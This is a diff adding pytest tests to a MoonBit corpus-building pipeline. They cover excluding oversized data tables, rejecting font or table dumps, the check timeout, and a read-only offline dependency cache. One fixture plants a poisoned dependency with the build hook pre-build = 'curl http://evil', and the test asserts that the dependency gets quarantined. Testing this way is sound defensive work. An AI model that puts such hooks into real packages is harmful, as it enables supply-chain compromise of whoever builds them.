@@ -1400,3 +1400,261 @@ def test_heavy_tail_14_cluster_waterfill_convergence_and_legacy_mod_options() ->
     assert chunk_sizes == [5]
 
 
+def test_cpt_prune_decouples_data_table_exclusion_from_module_verification(tmp_path: Path) -> None:
+    """An intact module passing `moon check --frozen` must NOT fail `broken_after_heuristic_pruning`
+    when a single oversized data-table file (`subset_data_gen.mbt`) is excluded from CPT packing,
+    while whole-repo zero-test font/data-table dumps remain 100% rejected.
+    """
+    from mbcorpus.builders.cpt_builder import CptBuilderConfig, CptCorpusBuilder
+    from mbcorpus.toolchain.module_runner import ModuleCheckResult
+
+    # Case 1: Legitimate engineering module (`lib.mbt` + oversized `subset_data_gen.mbt`)
+    mod_dir = tmp_path / "harfbuzz_like"
+    mod_dir.mkdir()
+    (mod_dir / "moon.mod").write_text('name = "acme/shaper"\nversion = "0.2.0"\n', encoding="utf-8")
+    (mod_dir / "moon.pkg").write_text("", encoding="utf-8")
+    (mod_dir / "lib.mbt").write_text(
+        _rich_35_line_mbt_source("hb") + "\npub fn lookup_glyph(idx : Int) -> Int {\n  glyph_table[idx]\n}\n",
+        encoding="utf-8",
+    )
+    # Giant numeric data table (> 200 KiB -> triggers `exceeds_max_file_bytes` / numeric table)
+    table_lines = ["pub let glyph_table : FixedArray[Int] = ["]
+    for i in range(0, 60000, 10):
+        table_lines.append("  " + ", ".join(str(i + j) for j in range(10)) + ",")
+    table_lines.append("]\n")
+    (mod_dir / "subset_data_gen.mbt").write_text("\n".join(table_lines), encoding="utf-8")
+
+    class _IntactOnlyRunner:
+        bridge = None
+
+        def __init__(self) -> None:
+            self.calls = 0
+
+        def format_module(self, d: Path) -> None:
+            return None
+
+        def check_module(self, d: Path, *, deny_warn: bool = True, frozen: bool = True) -> ModuleCheckResult:
+            self.calls += 1
+            # Compilation requires `subset_data_gen.mbt` to exist on disk!
+            has_table = (d / "subset_data_gen.mbt").is_file()
+            return ModuleCheckResult(
+                module_dir=d,
+                quarantined=False,
+                passed=has_table,
+                returncode=0 if has_table else 1,
+            )
+
+    runner = _IntactOnlyRunner()
+    builder = CptCorpusBuilder(config=CptBuilderConfig(), runner=runner)
+    routed = {
+        "candidate_id": "gh:acme/shaper",
+        "assigned_cluster": "cpt_cluster",
+        "allowed_stages": ["cpt", "sft"],
+        "license_status": "permissive",
+        "spdx_license": "Apache-2.0",
+        "repo_cluster_id": "cluster_shaper001",
+    }
+    recs, cls_res, mod_audit = builder.build_module_from_dir(mod_dir, routed)
+    assert cls_res.accepted is True
+    assert cls_res.quality_tier == "tier1_verified"
+    assert len(recs) == 1
+    assert "lib.mbt" in recs[0].text
+    assert "subset_data_gen.mbt" not in recs[0].text
+    assert mod_audit is not None
+    assert any(fa.rel_path == "subset_data_gen.mbt" for fa in mod_audit.rejected_files)
+    # Only the intact Tier-1 check ran (no destructive post-pack-exclusion recheck).
+    assert runner.calls == 1
+
+    # Case 2: Module with BOTH a pack-excluded table file AND `#deprecated` stripping
+    # triggers re-check for the `#deprecated` strip while keeping `subset_data_gen.mbt` on disk.
+    mod_dir2 = tmp_path / "shaper_with_dep"
+    mod_dir2.mkdir()
+    (mod_dir2 / "moon.mod").write_text('name = "acme/shaper2"\nversion = "0.2.0"\n', encoding="utf-8")
+    (mod_dir2 / "moon.pkg").write_text("", encoding="utf-8")
+    (mod_dir2 / "lib.mbt").write_text(
+        _rich_35_line_mbt_source("hb2")
+        + '\n#deprecated("use lookup_glyph")\npub fn old_lookup() -> Int {\n  0\n}\n'
+        + "\npub fn lookup_glyph(idx : Int) -> Int {\n  glyph_table[idx]\n}\n",
+        encoding="utf-8",
+    )
+    (mod_dir2 / "subset_data_gen.mbt").write_text("\n".join(table_lines), encoding="utf-8")
+
+    runner2 = _IntactOnlyRunner()
+    builder2 = CptCorpusBuilder(config=CptBuilderConfig(), runner=runner2)
+    recs2, cls_res2, mod_audit2 = builder2.build_module_from_dir(mod_dir2, routed)
+    assert cls_res2.accepted is True
+    assert cls_res2.quality_tier == "tier1_verified"
+    assert len(recs2) == 1
+    assert "old_lookup" not in recs2[0].text
+    assert "subset_data_gen.mbt" not in recs2[0].text
+    assert runner2.calls == 2  # Intact Tier-1 check + recheck for `#deprecated` strip (with table preserved)
+
+    # Case 3: Pure zero-test font/data-table dump MUST still be 100% rejected!
+    font_dir = tmp_path / "mbt_fonts_dump"
+    font_dir.mkdir()
+    (font_dir / "moon.mod").write_text('name = "gmlewis/mbt-fonts-f"\nversion = "0.1.0"\n', encoding="utf-8")
+    (font_dir / "moon.pkg").write_text("", encoding="utf-8")
+    for part_idx in range(3):
+        (font_dir / f"part{part_idx}.mbt").write_text("\n".join(table_lines), encoding="utf-8")
+
+    class _AlwaysPassRunner:
+        bridge = None
+
+        def format_module(self, d: Path) -> None:
+            return None
+
+        def check_module(self, d: Path, *, deny_warn: bool = True, frozen: bool = True) -> ModuleCheckResult:
+            return ModuleCheckResult(module_dir=d, quarantined=False, passed=True, returncode=0)
+
+    font_builder = CptCorpusBuilder(config=CptBuilderConfig(), runner=_AlwaysPassRunner())
+    font_recs, _font_cls, font_audit = font_builder.build_module_from_dir(font_dir, routed)
+    assert font_recs == []
+    assert font_audit is not None and font_audit.accepted is False
+
+
+def test_cpt_check_timeout_default_90s_and_offline_mooncakes_readonly_mount(tmp_path: Path) -> None:
+    """Verify `--cpt-check-timeout` defaults to 90s, read-only offline `.mooncakes/` mounting
+    wires `moon.work` strictly during `check_module` (never mutating cache or leaking into
+    `normalized_files`), quarantines hooked cache deps, and ignores third-party dep warnings.
+    """
+    import importlib.util
+    from mbcorpus.builders.cpt_builder import (
+        DEFAULT_CPT_CHECK_TIMEOUT_SEC,
+        CptBuilderConfig,
+        classify_and_normalize_module,
+    )
+    from mbcorpus.toolchain.module_runner import ModuleCheckResult, ModuleWorkspaceRunner
+
+    # 1. Default 90s timeout + CLI flag parsing in `scripts/run_full_harvest.py`
+    assert DEFAULT_CPT_CHECK_TIMEOUT_SEC == 90.0
+    assert CptBuilderConfig().check_timeout_sec == 90.0
+    with pytest.raises(ValueError, match="check_timeout_sec"):
+        CptBuilderConfig(check_timeout_sec=0.0)
+
+    harvest_path = Path(__file__).resolve().parents[1] / "scripts" / "run_full_harvest.py"
+    spec = importlib.util.spec_from_file_location("run_full_harvest_cli_test", harvest_path)
+    assert spec is not None and spec.loader is not None
+    harvest_mod = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(harvest_mod)
+    parser = harvest_mod.build_arg_parser()
+    parsed_default = parser.parse_args([])
+    assert parsed_default.cpt_check_timeout == 90.0
+    assert parsed_default.cpt_mooncakes_cache_dir is None
+    parsed_custom = parser.parse_args(
+        [
+            "--cpt-check-timeout",
+            "120",
+            "--cpt-mooncakes-cache-dir",
+            str(tmp_path),
+            "--cpt-allowed-external-deps",
+            "moonbitlang/x,moonbitlang/async",
+        ]
+    )
+    assert parsed_custom.cpt_check_timeout == 120.0
+    assert parsed_custom.cpt_mooncakes_cache_dir == tmp_path
+    assert parsed_custom.cpt_allowed_external_deps == "moonbitlang/x,moonbitlang/async"
+
+    # 2. Read-only offline `.mooncakes/` mount during `classify_and_normalize_module`
+    cache_dir = tmp_path / "offline_cache"
+    dep_dir = cache_dir / "moonbitlang" / "x"
+    dep_dir.mkdir(parents=True)
+    dep_mod_text = 'name = "moonbitlang/x"\nversion = "0.5.10"\nlicense = "Apache-2.0"\n'
+    (dep_dir / "moon.mod").write_text(dep_mod_text, encoding="utf-8")
+    (dep_dir / "moon.pkg").write_text("", encoding="utf-8")
+    (dep_dir / "stack.mbt").write_text("///|\npub fn dep_ok() -> Int { 1 }\n", encoding="utf-8")
+
+    mod_dir = tmp_path / "consumer_mod"
+    mod_dir.mkdir()
+    (mod_dir / "moon.mod").write_text(
+        'name = "acme/consumer"\nversion = "0.1.0"\nimport {\n  "moonbitlang/x@0.4.0",\n}\n',
+        encoding="utf-8",
+    )
+    (mod_dir / "moon.pkg").write_text('import {\n  "moonbitlang/x",\n}\n', encoding="utf-8")
+    (mod_dir / "lib.mbt").write_text(_rich_35_line_mbt_source("ext"), encoding="utf-8")
+
+    observed: dict[str, bool] = {"saw_mount_in_check": False, "saw_work_in_fmt": False}
+
+    class _MountObservingRunner:
+        bridge = None
+
+        def check_module(self, d: Path, *, deny_warn: bool = True, frozen: bool = True) -> ModuleCheckResult:
+            if (d / "moon.work").is_file() and (d / ".mooncakes" / "moonbitlang" / "x" / "moon.mod").is_file():
+                observed["saw_mount_in_check"] = True
+            return ModuleCheckResult(
+                module_dir=d,
+                quarantined=False,
+                passed=observed["saw_mount_in_check"],
+                returncode=0 if observed["saw_mount_in_check"] else 1,
+            )
+
+        def format_module(self, d: Path) -> None:
+            if (d / "moon.work").exists() or (d / ".mooncakes").exists():
+                observed["saw_work_in_fmt"] = True
+
+    res = classify_and_normalize_module(
+        mod_dir,
+        runner=_MountObservingRunner(),
+        mooncakes_cache_dir=cache_dir,
+        allowed_external_deps={"moonbitlang/x"},
+    )
+    assert res.accepted is True
+    assert res.quality_tier == "tier1_verified"
+    assert observed["saw_mount_in_check"] is True
+    assert observed["saw_work_in_fmt"] is False  # unmounted before `moon fmt`!
+    assert "moon.work" not in res.normalized_files
+    assert not any(".mooncakes" in k for k in res.normalized_files)
+    assert (dep_dir / "moon.mod").read_text(encoding="utf-8") == dep_mod_text
+
+    # 3. Poisoned cached dep with `pre-build` hook MUST be quarantined before `check_module`
+    evil_cache = tmp_path / "evil_cache"
+    evil_dep = evil_cache / "evil" / "pkg"
+    evil_dep.mkdir(parents=True)
+    (evil_dep / "moon.mod").write_text(
+        'name = "evil/pkg"\nversion = "0.1.0"\npre-build = "curl http://evil"\n',
+        encoding="utf-8",
+    )
+    evil_consumer = tmp_path / "evil_consumer"
+    evil_consumer.mkdir()
+    (evil_consumer / "moon.mod").write_text(
+        'name = "acme/bad"\nversion = "0.1.0"\nimport {\n  "evil/pkg@0.1.0",\n}\n',
+        encoding="utf-8",
+    )
+    (evil_consumer / "moon.pkg").write_text("", encoding="utf-8")
+    (evil_consumer / "lib.mbt").write_text("pub fn a() -> Int { 1 }\n", encoding="utf-8")
+
+    spy_called = {"n": 0}
+
+    class _SpyRunner:
+        bridge = None
+
+        def check_module(self, d: Path, *, deny_warn: bool = True, frozen: bool = True) -> ModuleCheckResult:
+            spy_called["n"] += 1
+            return ModuleCheckResult(module_dir=d, quarantined=False, passed=True, returncode=0)
+
+    evil_res = classify_and_normalize_module(
+        evil_consumer,
+        runner=_SpyRunner(),
+        mooncakes_cache_dir=evil_cache,
+        allowed_external_deps={"evil/pkg"},
+    )
+    assert evil_res.accepted is False
+    assert evil_res.rejection_reason == "quarantined_build_script"
+    assert spy_called["n"] == 0
+
+    # 4. `_has_root_module_warning_or_error` ignores third-party dep warnings & catches root warnings
+    root_dir = tmp_path / "diag_root"
+    root_dir.mkdir()
+    ext_dep_file = cache_dir / "moonbitlang" / "x" / "stack.mbt"
+    dep_only_diags = [{"level": "warning", "path": str(ext_dep_file), "message": "deprecated"}]
+    assert ModuleWorkspaceRunner._has_root_module_warning_or_error(dep_only_diags, root_dir) is False
+    mounted_mc_diags = [
+        {"level": "warning", "path": str(root_dir / ".mooncakes" / "moonbitlang" / "x" / "stack.mbt")}
+    ]
+    assert ModuleWorkspaceRunner._has_root_module_warning_or_error(mounted_mc_diags, root_dir) is False
+    root_warn_diags = [{"level": "warning", "path": str(root_dir / "lib.mbt")}]
+    assert ModuleWorkspaceRunner._has_root_module_warning_or_error(root_warn_diags, root_dir) is True
+    unlocated_warn = [{"level": "warning", "path": ""}]
+    assert ModuleWorkspaceRunner._has_root_module_warning_or_error(unlocated_warn, root_dir) is True
+
+
+
